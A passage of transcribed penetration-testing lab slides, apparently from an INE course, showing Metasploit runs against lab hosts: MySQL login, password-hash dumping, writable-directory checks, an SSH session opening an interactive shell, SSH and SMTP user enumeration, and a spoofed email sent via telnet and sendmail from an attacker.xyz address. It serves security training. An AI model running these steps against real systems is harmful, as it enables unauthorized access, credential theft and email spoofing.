+[*] demo.ine.local:3306  - You can open an MySQL session with these credentials and CreateSession set to true
+[*] Auxiliary module execution completed
+msf6 auxiliary(scanner/mysql/mysql_login) >
+
+Step 6: Run the auxiliary/admin/mysql/mysql_enum module.
+
+Commands:
+
+  use auxiliary/admin/mysql/mysql_enum
+  set USERNAME root
+  set PASSWORD twinkle
+  set RHOSTS demo.ine.local
+  run
+
+
+PAGE 35
+======
+
+[1] STEP 9 — mysql_hashdump, STEP 10 — mysql_schemadump
+
+Step 9: Run the auxiliary/scanner/mysql/mysql_hashdump module.
+
+Commands:
+
+  use auxiliary/scanner/mysql/mysql_hashdump
+  set USERNAME root
+  set PASSWORD twinkle
+  set RHOSTS demo.ine.local
+  run
+
+msf6 auxiliary(scanner/mysql/mysql_file_enum) > use auxiliary/scanner/mysql/mysql_hashdump
+[*] New in Metasploit 6.4 - This module can target a SESSION or an RHOST
+msf6 auxiliary(scanner/mysql/mysql_hashdump) > set USERNAME root
+USERNAME => root
+msf6 auxiliary(scanner/mysql/mysql_hashdump) > set PASSWORD twinkle
+PASSWORD => twinkle
+msf6 auxiliary(scanner/mysql/mysql_hashdump) > set RHOSTS demo.ine.local
+RHOSTS => demo.ine.local
+msf6 auxiliary(scanner/mysql/mysql_hashdump) > run
+
+[+] 192.89.45.3:3306 - Saving HashString as Loot: root:*A0E23B565BACCE3E70D223915ABF2554B2540144
+[+] 192.89.45.3:3306 - Saving HashString as Loot: root:
+[+] 192.89.45.3:3306 - Saving HashString as Loot: root:
+[+] 192.89.45.3:3306 - Saving HashString as Loot: root:
+[+] 192.89.45.3:3306 - Saving HashString as Loot: debian-sys-maint:*F4E71A0BE028B3688230B992EEAC70BC598FA723
+[+] 192.89.45.3:3306 - Saving HashString as Loot: root:*A0E23B565BACCE3E70D223915ABF2554B2540144
+[+] 192.89.45.3:3306 - Saving HashString as Loot: filetest:*81F5E21E35407D884A6CD4A731AEBFB6AF209E1B
+[+] 192.89.45.3:3306 - Saving HashString as Loot: ultra:*94BDCEBE19083CE2A1F959FD02F964C7AF4CFC29
+[+] 192.89.45.3:3306 - Saving HashString as Loot: guest:*17FD2DDCC01E0E66405FB1BA16F033188D18F646
+[+] 192.89.45.3:3306 - Saving HashString as Loot: gopher:*027ADC92DD1A83351C64ABCD8BD4BA16EEDA0AB0
+[+] 192.89.45.3:3306 - Saving HashString as Loot: backup:*E6DEAD2645D88071D28F004A209691AC60A72AC9
+[+] 192.89.45.3:3306 - Saving HashString as Loot: sysadmin:*78A1258090DAA81738418E11B73EB494596DFDD3
+[*] demo.ine.local:3306 - Scanned 1 of 1 hosts (100% complete)
+[*] Auxiliary module execution completed
+msf6 auxiliary(scanner/mysql/mysql_hashdump) >
+
+Step 10: Run the auxiliary/scanner/mysql/mysql_schemadump module.
+
+Commands:
+
+  use auxiliary/scanner/mysql/mysql_schemadump
+  set USERNAME root
+  set PASSWORD twinkle
+  set RHOSTS demo.ine.local
+  run
+
+
+PAGE 36
+======
+
+[1] STEP 11 — mysql_writable_dirs
+
+Step 11: Run the auxiliary/scanner/mysql/mysql_writable_dirs module.
+
+Commands:
+
+  use auxiliary/scanner/mysql/mysql_writable_dirs
+  set RHOSTS demo.ine.local
+  set USERNAME root
+  set PASSWORD twinkle
+  set DIR_LIST /usr/share/metasploit-framework/data/wordlists/directory.txt
+  run
+
+msf6 auxiliary(scanner/mysql/mysql_schemadump) > use auxiliary/scanner/mysql/mysql_writable_dirs
+[*] New in Metasploit 6.4 - This module can target a SESSION or an RHOST
+msf6 auxiliary(scanner/mysql/mysql_writable_dirs) > set RHOSTS demo.ine.local
+RHOSTS => demo.ine.local
+msf6 auxiliary(scanner/mysql/mysql_writable_dirs) > set USERNAME root
+USERNAME => root
+msf6 auxiliary(scanner/mysql/mysql_writable_dirs) > set PASSWORD twinkle
+PASSWORD => twinkle
+msf6 auxiliary(scanner/mysql/mysql_writable_dirs) > set DIR_LIST /usr/share/metasploit-framework/data/wordlists/directory.txt
+DIR_LIST => /usr/share/metasploit-framework/data/wordlists/directory.txt
+msf6 auxiliary(scanner/mysql/mysql_writable_dirs) > run
+
+[!] 192.89.45.3:3306 - For every writable directory found, a file called hKntHGFa with the text test will be written to the directory.
+[*] 192.89.45.3:3306 - Login...
+[*] 192.89.45.3:3306 - Checking /tmp ...
+[+] 192.89.45.3:3306 - /tmp is writeable
+[*] 192.89.45.3:3306 - Checking /etc/passwd ...
+[!] 192.89.45.3:3306 - Can't create/write to file '/etc/passwd/hKntHGFa' (Errcode: 20)
+[*] 192.89.45.3:3306 - Checking /etc/shadow ...
+[!] 192.89.45.3:3306 - Can't create/write to file '/etc/shadow/hKntHGFa' (Errcode: 20)
+[*] 192.89.45.3:3306 - Checking /root ...
+[+] 192.89.45.3:3306 - /root is writeable
+[*] 192.89.45.3:3306 - Checking /home ...
+[!] 192.89.45.3:3306 - Can't create/write to file '/home/hKntHGFa' (Errcode: 13)
+[*] 192.89.45.3:3306 - Checking /etc ...
+[!] 192.89.45.3:3306 - Can't create/write to file '/etc/hKntHGFa' (Errcode: 13)
+[*] 192.89.45.3:3306 - Checking /etc/hosts ...
+[!] 192.89.45.3:3306 - Can't create/write to file '/etc/hosts/hKntHGFa' (Errcode: 20)
+[*] 192.89.45.3:3306 - Checking /usr/share ...
+[!] 192.89.45.3:3306 - Can't create/write to file '/usr/share/hKntHGFa' (Errcode: 13)
+[*] 192.89.45.3:3306 - Checking /etc/config ...
+[!] 192.89.45.3:3306 - Can't create/write to file '/etc/config/hKntHGFa' (Errcode: 2)
+[*] 192.89.45.3:3306 - Checking /data ...
+[!] 192.89.45.3:3306 - Can't create/write to file '/data/hKntHGFa' (Errcode: 2)
+[*] 192.89.45.3:3306 - Checking /webdav ...
+
+
+PAGE 37
+======
+
+[1] SSH ENUMERATION
+
+SSH (Secure Shell) is a remote administration protocol that offers encryption and
+is the successor to Telnet.
+
+It is typically used for remote access to servers and systems.
+
+SSH uses TCP port 22 by default, however, like other services, it can be
+configured to use any other open TCP port.
+
+We can utilize auxiliary modules to enumerate the version of SSH running on the
+target as well as perform brute-force attacks to identify passwords that can
+consequently provide us remote access to a target.
+
+
+[2] MSF — auxiliary/scanner/ssh/ssh_version
+
+msf5 auxiliary(scanner/ssh/ssh_version) > show options
+
+Module options (auxiliary/scanner/ssh/ssh_version):
+
+   Name     Current Setting  Required  Description
+   ----     ---------------  --------  -----------
+   RHOSTS   192.30.120.3     yes       The target host(s), range CIDR identifier, or hosts file with syntax 'file:<path>'
+   RPORT    22               yes       The target port (TCP)
+   THREADS  1                yes       The number of concurrent threads (max one per host)
+   TIMEOUT  30               yes       Timeout for the SSH probe
+
+msf5 auxiliary(scanner/ssh/ssh_version) > run
+
+[+] 192.30.120.3:22 - SSH server version: SSH-2.0-OpenSSH_7.9p1 Ubuntu-10 ( service.version=7.9p1 openssh.comment=Ubuntu-10 service.vendor=OpenBSD service.family=OpenSSH service.product=OpenSSH service.cpe23=cpe:/a:openbsd:openssh:7.9p1 os.vendor=Ubuntu os.family=Linux os.product=Linux os.version=19.04 os.cpe23=cpe:/o:canonical:ubuntu_linux:19.04 service.protocol=ssh fingerprint_db=ssh.banner )
+[*] 192.30.120.3:22 - Scanned 1 of 1 hosts (100% complete)
+[*] Auxiliary module execution completed
+msf5 auxiliary(scanner/ssh/ssh_version) > search openssh
+
+Matching Modules
+================
+
+ #  Name                                        Disclosure Date  Rank       Check  Description
+ -  ----                                        ---------------  ----       -----  -----------
+ 0  auxiliary/scanner/ssh/ssh_enumusers                          normal     No     SSH Username Enumeration
+ 1  exploit/windows/local/trusted_service_path   2001-10-25       excellent  Yes    Windows Service Trusted Path Privilege Escalation
+ 2  post/multi/gather/ssh_creds                                   normal     No     Multi Gather OpenSSH PKI Credentials Collection
+ 3  post/windows/manage/forward_pageant                           normal     No     Forward SSH Agent Requests To Remote Pageant
+ 4  post/windows/manage/install_ssh                               normal     No     Install OpenSSH for Windows
+
+msf5 auxiliary(scanner/ssh/ssh_version) >
+
+
+PAGE 38
+======
+
+[1] MSF — INTERACTING WITH THE OPEN SSH SESSION
+
+Id  Name   Type     Information                           Connection
+--  ----   ----     -----------                           ----------
+ 1  shell  unknown  SSH sysadmin:hailey (192.30.120.3:22)  192.30.120.2:34395 -> 192.30.120.3:22 (192.30.120.3)
+
+msf5 auxiliary(scanner/ssh/ssh_login) > sessions 1
+[*] Starting interaction with 1...
+
+Welcome to Ubuntu 19.04 (GNU/Linux 5.4.0-88-generic x86_64)
+
+ * Documentation:  https://help.ubuntu.com
+ * Management:     https://landscape.canonical.com
+ * Support:        https://ubuntu.com/advantage
+
+This system has been minimized by removing packages and content that are
+not required on a system that users do not log into.
+
+To restore this content, you can run the 'unminimize' command.
+
+The programs included with the Ubuntu system are free software;
+the exact distribution terms for each program are described in the
+individual files in /usr/share/doc/*/copyright.
+
+Ubuntu comes with ABSOLUTELY NO WARRANTY, to the extent permitted by
+applicable law.
+
+ls
+/bin/bash -i
+bash: cannot set terminal process group (67): Inappropriate ioctl for device
+bash: no job control in this shell
+sysadmin@victim-1:~$ ls
+ls
+sysadmin@victim-1:~$ whoami
+whoami
+sysadmin
+sysadmin@victim-1:~$
+
+
+[2] MSF — auxiliary/scanner/ssh/ssh_enumusers
+
+Module options (auxiliary/scanner/ssh/ssh_enumusers):
+
+   Name         Current Setting  Required  Description
+   ----         ---------------  --------  -----------
+   CHECK_FALSE  false            no        Check for false positives (random username)
+   Proxies                       no        A proxy chain of format type:host:port[,type:host:port][...]
+   RHOSTS       192.30.120.3     yes       The target host(s), range CIDR identifier, or hosts file with syntax 'file:<path>'
+   RPORT        22               yes       The target port
+   THREADS      1                yes       The number of concurrent threads (max one per host)
+   THRESHOLD    10               yes       Amount of seconds needed before a user is considered found (timing attack only)
+   USERNAME                      no        Single username to test (username spray)
+   USER_FILE                     no        File containing usernames, one per line
+
+Auxiliary action:
+
+   Name              Description
+   ----              -----------
+   Malformed Packet  Use a malformed packet
+
+msf5 auxiliary(scanner/ssh/ssh_enumusers) > set USER_FILE /usr/share/metasploit-framework/data/wordlists/common_users.txt
+USER_FILE => /usr/share/metasploit-framework/data/wordlists/common_users.txt
+msf5 auxiliary(scanner/ssh/ssh_enumusers) > run
+
+[*] 192.30.120.3:22 - SSH - Using malformed packet technique
+[*] 192.30.120.3:22 - SSH - Starting scan
+[+] 192.30.120.3:22 - SSH - User 'sysadmin' found
+[+] 192.30.120.3:22 - SSH - User 'rooty' found
+[+] 192.30.120.3:22 - SSH - User 'demo' found
+[+] 192.30.120.3:22 - SSH - User 'auditor' found
+[+] 192.30.120.3:22 - SSH - User 'anon' found
+[+] 192.30.120.3:22 - SSH - User 'administrator' found
+[+] 192.30.120.3:22 - SSH - User 'diag' found
+[*] Scanned 1 of 1 hosts (100% complete)
+[*] Auxiliary module execution completed
+msf5 auxiliary(scanner/ssh/ssh_enumusers) >
+
+
+PAGE 39
+======
+
+[1] SMTP ENUMERATION
+
+SMTP (Simple Mail Transfer Protocol) is a communication protocol that is used for
+the transmission of email.
+
+SMTP uses TCP port 25 by default. It can also be configured to run on TCP port
+465 and 587.
+
+We can utilize auxiliary modules to enumerate the version of SMTP as well as
+user accounts on the target system.
+
+
+[2] MSF — SEARCHING FOR SMTP AUXILIARY MODULES
+
+msf5 > search type:auxiliary name:smtp
+
+Matching Modules
+================
+
+ #  Name                                     Disclosure Date  Rank    Check  Description
+ -  ----                                     ---------------  ----    -----  -----------
+ 1  auxiliary/client/smtp/emailer                             normal  No     Generic Emailer (SMTP)
+ 2  auxiliary/dos/smtp/sendmail_prescan       2003-09-17       normal  No     Sendmail SMTP Address prescan Memory Corruption
+ 3  auxiliary/fuzzers/smtp/smtp_fuzzer                         normal  Yes    SMTP Simple Fuzzer
+ 4  auxiliary/scanner/smtp/smtp_enum                           normal  Yes    SMTP User Enumeration Utility
+ 5  auxiliary/scanner/smtp/smtp_ntlm_domain                    normal  Yes    SMTP NTLM Domain Extraction
+ 6  auxiliary/scanner/smtp/smtp_relay                          normal  Yes    SMTP Open Relay Detection
+ 7  auxiliary/scanner/smtp/smtp_version                        normal  Yes    SMTP Banner Grabber
+ 8  auxiliary/server/capture/smtp                              normal  No     Authentication Capture: SMTP
+
+msf5 >
+
+
+PAGE 40
+======
+
+[1] MSF — info FOR auxiliary/scanner/smtp/smtp_enum
+
+msf5 auxiliary(scanner/smtp/smtp_enum) > info
+
+       Name: SMTP User Enumeration Utility
+     Module: auxiliary/scanner/smtp/smtp_enum
+    License: Metasploit Framework License (BSD)
+       Rank: Normal
+
+Provided by:
+  Heyder Andrade <heyder@alligatorteam.org>
+  nebulus
+
+Check supported:
+  Yes
+
+Basic options:
+  Name       Current Setting                                                 Required  Description
+  ----       ---------------                                                 --------  -----------
+  RHOSTS     192.108.85.3                                                    yes       The target address range or CIDR identifier
+  RPORT      25                                                              yes       The target port (TCP)
+  THREADS    1                                                               yes       The number of concurrent threads
+  UNIXONLY   true                                                            yes       Skip Microsoft bannered servers when testing unix users
+  USER_FILE  /usr/share/metasploit-framework/data/wordlists/unix_users.txt   yes       The file that contains a list of probable users accounts.
+
+Description:
+  The SMTP service has two internal commands that allow the
+  enumeration of users: VRFY (confirming the names of valid users) and
+  EXPN (which reveals the actual address of users aliases and lists of
+  e-mail (mailing lists)). Through the implementation of these SMTP
+  commands can reveal a list of valid users.
+
+References:
+  http://www.ietf.org/rfc/rfc2821.txt
+  OSVDB (12551)
+  https://cvedetails.com/cve/CVE-1999-0531/
+
+msf5 auxiliary(scanner/smtp/smtp_enum) >
+
+
+[2] MSF — RUNNING auxiliary/scanner/smtp/smtp_enum
+
+msf5 auxiliary(scanner/smtp/smtp_enum) > run
+
+[*] 192.108.85.3:25      - 192.108.85.3:25 Banner: 220 openmailbox.xyz ESMTP Postfix: Welcome to our mail server.
+[+] 192.108.85.3:25      - 192.108.85.3:25 Users found: , admin, administrator, backup, bin, daemon, games, gnats, irc, list, lp, mail, man, news, nobody,
+postmaster, proxy, sync, sys, uucp, www-data
+[*] 192.108.85.3:25      - Scanned 1 of 1 hosts (100% complete)
+[*] Auxiliary module execution completed
+msf5 auxiliary(scanner/smtp/smtp_enum) >
+
+
+PAGE 41
+======
+
+[1] STEP 4 — DOES USER "admin" EXIST? (netcat + VRFY)
+
+[screenshot begins with the tail of the previous step's command box]
+
+  nc demo.ine.local 25
+
+┌──(root㉿INE)-[~]
+└─# nc demo.ine.local 25
+220 openmailbox.xyz ESMTP Postfix: Welcome to our mail server.
+
+Step 4: Does user "admin" exist on the server machine? Connect to SMTP service using
+netcat and check manually.
+
+Answer:
+
+  Yes
+
+Command:
+
+  VRFY admin@openmailbox.xyz
+
+┌──(root㉿INE)-[~]
+└─# nc demo.ine.local 25
+220 openmailbox.xyz ESMTP Postfix: Welcome to our mail server.
+VRFY admin@openmailbox.xyz
+252 2.0.0 admin@openmailbox.xyz
+
+
+PAGE 42
+======
+
+[1] STEP 6 — CHECKING THE SUPPORTED SMTP COMMANDS WITH telnet
+
+Step 6: What commands can be used to check the supported commands/capabilities?
+Connect to SMTP service using telnet and check.
+
+Commands:
+
+  telnet demo.ine.local 25
+  HELO attacker.xyz
+  EHLO attacker.xyz
+
+┌──(root㉿INE)-[~]
+└─# telnet demo.ine.local 25
+Trying 192.146.134.3...
+Connected to demo.ine.local.
+Escape character is '^]'.
+220 openmailbox.xyz ESMTP Postfix: Welcome to our mail server.
+HELO attacker.xyz
+250 openmailbox.xyz
+EHLO attacker.xyz
+250-openmailbox.xyz
+250-PIPELINING
+250-SIZE 10240000
+250-VRFY
+250-ETRN
+250-STARTTLS
+250-ENHANCEDSTATUSCODES
+250-8BITMIME
+250-DSN
+250 SMTPUTF8
+
+
+PAGE 43
+======
+
+[1] STEP 9 — SENDING A FAKE MAIL TO THE root USER WITH telnet
+
+Step 9: Connect to SMTP service using telnet and send a fake mail to root user.
+
+Commands:
+
+  telnet demo.ine.local 25
+  HELO attacker.xyz
+  mail from: admin@attacker.xyz
+  rcpt to:root@openmailbox.xyz
+  data
+  Subject: Hi Root
+  Hello,
+  This is a fake mail sent using telnet command.
+  From,
+  Admin
+  .
+
+[the following line is overlaid on the slide in a white/red highlighted box and is
+cut off at the right edge]
+
+  sendmail -f admin@attacker.xyz -t root@openmailbox.xyz -s demo.ine.local -u Fakemail -m "Hi root, a fake from admin" -o tls=no
+
+Note: There is a dot(.) in the last line which indicates the termination of data.
+
+┌──(root㉿INE)-[~]
+└─# telnet demo.ine.local 25
+Trying 192.146.134.3...
+Connected to demo.ine.local.
+Escape character is '^]'.
+220 openmailbox.xyz ESMTP Postfix: Welcome to our mail server.
+HELO attacker.xyz
+250 openmailbox.xyz
+mail from: admin@attacker.xyz
+250 2.1.0 Ok
+rcpt to:root@openmailbox.xyz
+250 2.1.5 Ok
+data
+Subject: Hi Root
+Hello,
+This is a fake mail sent using telnet command.
+From,
+Admin
+.354 End data with <CR><LF>.<CR><LF>
+
+250 2.0.0 Ok: queued as F26B016D4E8E
